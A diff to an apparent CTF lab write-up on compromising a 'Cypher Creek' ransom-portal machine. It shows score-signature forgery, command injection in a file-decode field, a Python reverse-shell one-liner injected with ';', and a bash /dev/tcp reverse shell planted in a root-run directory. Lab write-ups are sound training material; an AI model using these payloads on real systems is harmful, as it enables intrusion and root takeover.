@@ -36,13 +36,13 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 7.81 seconds
 ```
 
-By looking at the result, I saw a service running on port 31337. By looking on google what it was, I saw that it was a python module to run websites. So I opened it and saw a mini game!
+By looking at the result, I saw a service running on port 31337. By looking on google what it was, I saw that it was a python module to run websites. So I opened it in http://IP:31337 and saw a mini game!
 
 ![Cypher Creek ransom portal](/img/writeups/yetiransomportal.png)
 
 The first thing I did was try to play this little game where you need to click on the yeti before it disappeard. But it is obviously rigged, I couldn't score more than 4.
 
-I opened burp suite in the hope of repeating the request with a big score but there is a signature. So obviously when I sent the request, I got a `signature invalid` response.
+I opened burp suite in the hope of repeating the request sent at the end of the minigame (in `/api/score`) with a big score but there is a signature parameter. So obviously when I sent the request, I got a `signature invalid` response.
 
 By looking at the source code, I saw the link of two js files, one for the game and one named "sha256.js", which is interesting since I need a signature to repeat the request.
 
@@ -71,18 +71,25 @@ async function submitScore(finalScore) {
 }
 ```
 
-I called this function in the browser's console with a score of 10000 and bingo, I got the first flag!
+Basically, this function generates a secret hash for the signature based on the score and a secret that I don't have access to, and send the request to `/api/score` to see if I validate the minigame.
+
+So I called this function in the browser's console with a score of 10000 and bingo, I got the first flag!
 
 ![Yeti game beaten successfully](/img/writeups/beatedyetisgame.png)
 
-and boom, I'm in the vault and can decrypt all the files, but most importantly, I have a field vulnerable to code injection, I can write my commands and the system executes it!
+# Second Flag
 
-By looking with some ls, I find a `user.txt` file and with that, I got my second flag!
+By beating the minigame, I have access to the vault and can decrypt all the files, but most importantly,
+the field to input files to decode is vulnerable to code injection, I can write my commands and the system executes it!
+
+By looking around with some ls, I find a `user.txt` file and with that, I got my second flag!
+
+# Third Flag
 
 Okay, now's the time to get a reverse shell, I go to my favorite website, aka revshells.com and get the python3 #2 payload:
 
 ```
-;python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.81.118.125",9001));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("sh")'
+;python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("MY_IP",9001));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("sh")'
 ```
 
 And by setting up a listener on the attackbox, I get a connection to the machine as the user relay!
@@ -113,7 +120,9 @@ su operator
 By going to this directory, I found a file called `flag_enum.txt`!
 And with that, my third flag!
 
-Again, with the bash history, there is `su operator` just after running the script keygen.py. By doing the same thing, I get a key that I try to use to switch to the operator user and got access to the operator user! And by switching to its home directory, I got the operator's flag!
+# Fourth Flag
+
+Again, with the bash history, there is `su operator` just after running the script keygen.py. By doing the same thing, I get a key that I try to use to switch to the operator user as a password and got access to the operator user! And by switching to its home directory, I got the operator's flag!
 
 ```
 relay@tryhackme-2404:/opt/cypher-stream$ ./keygen.py
@@ -127,5 +136,14 @@ operator@tryhackme-2404:~$ cat operator.txt
 THM{same_recipe_every_time}
 ```
 
-When I was looking in /opt/cypher-stream, I saw an interesting script which was running all files dropped in operator/maintenance, also, the README in the operator home told me the same thing, I can place files in the directory and they will be executed as root!
-So I created a basic bash file with my reverse shell and set up a listener on another terminal and just like that, got root access on the machine and the last flag located in /root/root.txt!
+# Last Flag
+
+When I was looking in `/opt/cypher-stream`, I saw an interesting script which was running all files dropped in operator/maintenance, also, the README in the operator home told me the same thing, I can place files in the directory and they will be executed as root!
+So I created a basic bash file with my reverse shell in it :
+
+```sh
+#!/bin/sh
+sh -i >& /dev/tcp/MY_IP/4444 0>&1
+```
+
+and set up a listener on another terminal and just like that, got root access on the machine and the last flag located in `/root/root.txt`!
